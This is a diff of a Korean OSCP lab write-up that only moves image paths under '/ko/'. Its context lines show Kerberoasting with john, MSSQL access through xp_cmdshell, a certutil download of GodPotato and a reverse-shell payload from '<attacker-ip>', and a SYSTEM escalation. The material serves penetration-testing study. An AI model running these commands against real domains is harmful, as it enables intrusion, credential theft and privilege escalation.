@@ -60,7 +60,7 @@ imacket-smbclient -k -no-pass "<domain>/<user>@<target>"
 
 발판이 생기면 가장 먼저 공유 폴더를 돌며 서비스 계정 이름의 단서(문서, 스크립트, 설정 파일)를 찾습니다.
 
-![사내 IT 지원 페이지 예시 화면 — 실제 계정명과 이메일 도메인은 마스킹](/OSCP/images/oscp-support-page-leak.png)
+![사내 IT 지원 페이지 예시 화면 — 실제 계정명과 이메일 도메인은 마스킹](/ko/OSCP/images/oscp-support-page-leak.png)
 
 ---
 
@@ -85,7 +85,7 @@ john tgs.txt --wordlist=/usr/share/wordlists/rockyou.txt
 
 여기서 평문 비밀번호가 나오면, 그 서비스 계정으로 다시 TGT를 발급받아 다음 단계로 넘어갑니다.
 
-![john + rockyou.txt 로 Kerberoast TGS 해시를 크랙하는 화면, 실제 크랙된 비밀번호 값은 마스킹](/OSCP/images/oscp-kerberoast-crack.png)
+![john + rockyou.txt 로 Kerberoast TGS 해시를 크랙하는 화면, 실제 크랙된 비밀번호 값은 마스킹](/ko/OSCP/images/oscp-kerberoast-crack.png)
 
 ---
 
@@ -120,7 +120,7 @@ export KRB5CCNAME="$PWD/administrator.ccache"
 impacket-mssqlclient -k -no-pass "<domain>/administrator@<dc-hostname>"
 ```
 
-![xp_cmdshell 활성화 후 whoami 실행 — SQL 로그인은 administrator지만 실제 OS whoami 결과는 서비스 계정으로 나오는 것을 확인 (도메인명은 마스킹)](/OSCP/images/oscp-delegation-whoami.png)
+![xp_cmdshell 활성화 후 whoami 실행 — SQL 로그인은 administrator지만 실제 OS whoami 결과는 서비스 계정으로 나오는 것을 확인 (도메인명은 마스킹)](/ko/OSCP/images/oscp-delegation-whoami.png)
 
 ---
 
@@ -142,7 +142,7 @@ EXEC xp_cmdshell 'whoami /priv';
 -- 출력에서 SeImpersonatePrivilege: Enabled 확인
 ```
 
-![xp_cmdshell 로 띄운 셸에서 whoami /priv 실행, SeImpersonatePrivilege 가 Enabled 상태인 것을 확인 (타깃 IP·로그 파일명은 마스킹)](/OSCP/images/oscp-seimpersonate.png)
+![xp_cmdshell 로 띄운 셸에서 whoami /priv 실행, SeImpersonatePrivilege 가 Enabled 상태인 것을 확인 (타깃 IP·로그 파일명은 마스킹)](/ko/OSCP/images/oscp-seimpersonate.png)
 
 ```powershell
 # [타깃 호스트 명령 실행] 공격자 웹 서버에서 리버스 셸 페이로드와 GodPotato 다운로드
@@ -153,7 +153,7 @@ certutil -urlcache -f http://<attacker-ip>/GodPotato-NET4.exe GodPotato-NET4.exe
 .\GodPotato-NET4.exe -cmd "C:\Windows\Temp\shell.exe"
 ```
 
-![GodPotato 실행 로그 — DCOM 토큰 가장으로 NT AUTHORITY\SYSTEM 토큰을 탈취하는 순간 (상단 접속 로그의 타깃 IP는 마스킹)](/OSCP/images/oscp-godpotato-system.png)
+![GodPotato 실행 로그 — DCOM 토큰 가장으로 NT AUTHORITY\SYSTEM 토큰을 탈취하는 순간 (상단 접속 로그의 타깃 IP는 마스킹)](/ko/OSCP/images/oscp-godpotato-system.png)
 
 ---
 
